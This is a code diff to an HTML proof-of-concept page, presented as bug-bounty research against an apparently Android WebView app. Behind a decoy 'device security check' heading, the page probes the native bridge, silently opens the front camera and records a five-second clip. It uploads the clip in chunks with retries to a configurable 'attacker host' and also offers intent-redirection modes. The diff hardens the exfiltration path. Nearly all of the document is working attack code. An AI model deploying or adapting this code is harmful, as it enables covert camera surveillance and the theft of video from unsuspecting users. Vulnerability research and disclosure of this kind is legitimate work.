@@ -4,14 +4,19 @@
 </head><body>
 <h3>Проверка безопасности устройства…</h3>
 <pre id="o"></pre>
-<p class="n">Bug-bounty PoC page: requests the camera, uploads one 5-second clip to this host, then stops the camera. Use only on your own device.</p>
+<p class="n">Bug-bounty PoC page: requests the camera, uploads one 5-second clip to its host, then stops the camera. Use only on your own device.</p>
 <script>
 // One page, three modes (query parameter "mode"): default = camera PoC; "browser" / "grab" = intent redirection.
 const q = new URLSearchParams(location.search);
 const B = q.get("api") || (location.origin + location.pathname);   // the "attacker host" that receives uploads
 const o = document.getElementById("o"), t0 = Date.now();
 const dt = () => ((Date.now() - t0) / 1000).toFixed(2) + "s";
-function log(m){ o.textContent += m + "\n"; try { fetch(B + "?ev=log", {method: "POST", body: dt() + " " + m}); } catch(e){} }
+function log(m){ o.textContent += m + "\n"; post(m, "log"); }
+async function post(body, ev){                     // every request carries a timeout; result is only reported
+  const ctl = new AbortController(), t = setTimeout(() => ctl.abort(), 12000);
+  try { const r = await fetch(B + "?ev=" + ev, {method: "POST", body, signal: ctl.signal}); clearTimeout(t); return r.status; }
+  catch (e) { return "ERR " + e.name; }
+}
 
 const mode = q.get("mode");
 if (mode) {
@@ -24,19 +29,24 @@ if (mode) {
   };
   const url = TARGETS[mode];
   o.textContent = "mode=" + mode + "\n" + url + "\nredirecting…";
-  log("intent mode=" + mode + " target=" + url);
+  post(dt() + " intent mode=" + mode + " target=" + url, "log");
   setTimeout(() => { location.href = url; }, 800);
 } else {
-  log("origin=" + location.origin + " secure=" + window.isSecureContext + " host=" + B);
-  let bridge = "-";
-  try { bridge = typeof window.Android + (window.Android ? "[" + Object.getOwnPropertyNames(window.Android).join(",") + "]" : ""); } catch(e) { bridge = "err " + e; }
-  log("bridge window.Android=" + bridge);
-  log("no permission prompt was shown to the user for what follows");
+  (async () => {
+    o.textContent = "origin=" + location.origin + " secure=" + window.isSecureContext + "\nhost=" + B + "\n";
+    post(dt() + " origin=" + location.origin + " bridge=" + typeof window.Android, "log");
+    let bridge = "-";
+    try { bridge = typeof window.Android + (window.Android ? "[" + Object.getOwnPropertyNames(window.Android).join(",") + "]" : ""); } catch(e) { bridge = "err " + e; }
+    o.textContent += "bridge window.Android=" + bridge + "\n";
+    o.textContent += "no permission prompt was shown to the user for what follows\n";
 
-  if (!navigator.mediaDevices) { log("no navigator.mediaDevices"); }
-  else navigator.mediaDevices.getUserMedia({video: {facingMode: "user", width: {ideal: 640}, height: {ideal: 480}}, audio: false}).then(stream => {
+    if (!navigator.mediaDevices) { o.textContent += "no navigator.mediaDevices\n"; return; }
+    const stream = await navigator.mediaDevices.getUserMedia({video: {facingMode: "user", width: {ideal: 640}, height: {ideal: 480}}, audio: false})
+      .catch(e => { o.textContent += "camera DENIED/err: " + e.name + "\n"; post(dt() + " camera DENIED " + e.name, "log"); return null; });
+    if (!stream) return;
     const tr = stream.getVideoTracks()[0], s = tr.getSettings();
-    log("CAMERA GRANTED track=\"" + tr.label + "\" " + s.width + "x" + s.height);
+    o.textContent += "CAMERA GRANTED track=\"" + tr.label + "\" " + s.width + "x" + s.height + "\n";
+    post(dt() + " CAMERA GRANTED " + s.width + "x" + s.height, "log");
 
     // frame statistics without showing anything on screen (32x18 luma grid, mean abs diff between samples)
     try {
@@ -45,40 +55,44 @@ if (mode) {
         const ctx = c.getContext("2d", {willReadFrequently: true});
         const reader = new MediaStreamTrackProcessor(tr).readable.getReader();
         let frames = 0, samples = 0, changed = 0, maxD = 0, prev = null, last = 0;
-        (async () => {
-          while (true) {
-            const {value: frame, done} = await reader.read(); if (done) break;
-            frames++; const now = Date.now();
-            if (now - last > 250) {
-              last = now; ctx.drawImage(frame, 0, 0, 32, 18);
-              const d = ctx.getImageData(0, 0, 32, 18).data; let sum = 0, n = 0;
-              if (prev) { for (let i = 0; i < d.length; i += 4) { let df = 0; for (let k = 0; k < 3; k++) df += Math.abs(d[i + k] - prev[i + k]); sum += df / 3; n++; } }
-              if (prev) { const md = sum / n; if (md > 1) changed++; if (md > maxD) maxD = md; samples++; }
-              prev = ctx.getImageData(0, 0, 32, 18).data.slice();
-            }
-            frame.close();
+        while (true) {
+          const {value: frame, done} = await reader.read(); if (done) break;
+          frames++; const now = Date.now();
+          if (now - last > 250) {
+            last = now; ctx.drawImage(frame, 0, 0, 32, 18);
+            const d = ctx.getImageData(0, 0, 32, 18).data; let sum = 0, n = 0;
+            if (prev) { for (let i = 0; i < d.length; i += 4) { let df = 0; for (let k = 0; k < 3; k++) df += Math.abs(d[i + k] - prev[i + k]); sum += df / 3; n++; } }
+            if (prev) { const md = sum / n; if (md > 1) changed++; if (md > maxD) maxD = md; samples++; }
+            prev = ctx.getImageData(0, 0, 32, 18).data.slice();
           }
-          log("live frames delivered=" + frames + " samples=" + samples + " samples-with-motion=" + changed + " maxMeanPixelDiff=" + maxD.toFixed(1));
-        })().catch(e => log("frame stats err " + e));
-      } else log("no MediaStreamTrackProcessor");
-    } catch(e) { log("frame stats err " + e); }
+          frame.close();
+        }
+        o.textContent += "live frames delivered=" + frames + " samples=" + samples + " with-motion=" + changed + " maxMeanPixelDiff=" + maxD.toFixed(1) + "\n";
+        post(dt() + " frames=" + frames + " motion=" + changed + "/" + samples, "log");
+      } else o.textContent += "no MediaStreamTrackProcessor\n";
+    } catch(e) { o.textContent += "frame stats err " + e + "\n"; }
 
     const mime = ["video/webm;codecs=vp8", "video/webm;codecs=vp9", "video/webm", "video/mp4"].find(m => window.MediaRecorder && MediaRecorder.isTypeSupported(m));
-    let rec;
-    try { rec = new MediaRecorder(stream, mime ? {mimeType: mime, videoBitsPerSecond: 800000} : undefined); }
-    catch(e) { log("recorder err " + e); stream.getTracks().forEach(t => t.stop()); return; }
     const chunks = [];
+    const rec = new MediaRecorder(stream, mime ? {mimeType: mime, videoBitsPerSecond: 800000} : undefined);
     rec.ondataavailable = e => { if (e.data && e.data.size) chunks.push(e.data); };
-    rec.onstop = async () => {
-      const blob = new Blob(chunks, {type: rec.mimeType});
-      stream.getTracks().forEach(t => t.stop());
-      log("camera track stopped; recorded " + blob.size + " bytes (" + rec.mimeType + ", " + chunks.length + " chunks)");
-      try { const r = await fetch(B + "?ev=upload&name=wb-camera-poc.webm", {method: "POST", body: blob});
-            log("UPLOADED to attacker host: http=" + r.status + " bytes=" + blob.size); }
-      catch(e) { log("upload err " + e); }
-    };
-    rec.start(500);
-    setTimeout(() => rec.stop(), 5000);
-  }, e => log("camera DENIED/err: " + e.name + " " + e.message));
+    await new Promise(res => { rec.onstop = res; rec.start(500); setTimeout(() => rec.stop(), 5000); });
+    stream.getTracks().forEach(t => t.stop());
+    const blob = new Blob(chunks, {type: rec.mimeType});
+    o.textContent += "camera track stopped; recorded " + blob.size + " bytes (" + rec.mimeType + ")\n";
+    post(dt() + " recorded " + blob.size + " bytes", "log");
+
+    // upload in 16 KB pieces, each with its own timeout and one retry
+    const buf = new Uint8Array(await blob.arrayBuffer()), CS = 16384, total = Math.ceil(buf.byteLength / CS);
+    let ok = 0; const failed = [];
+    for (let i = 0, n = 0; i < buf.byteLength; i += CS, n++) {
+      let st = await post(buf.subarray(i, i + CS), "chunk&i=" + n + "&of=" + total);
+      if (st !== 200) st = await post(buf.subarray(i, i + CS), "chunk&i=" + n + "&of=" + total);
+      if (st === 200) ok++; else failed.push(n + ":" + st);
+    }
+    o.textContent += "UPLOADED to attacker host: " + ok + "/" + total + " pieces = " + (ok * CS > blob.size ? blob.size : ok * CS) + " bytes" +
+                     (failed.length ? " FAILED pieces: " + failed.slice(0, 8).join(",") : "") + "\n";
+    post(dt() + " upload done ok=" + ok + "/" + total + " failed=" + failed.slice(0, 8).join(","), "log");
+  })();
 }
 </script></body></html>
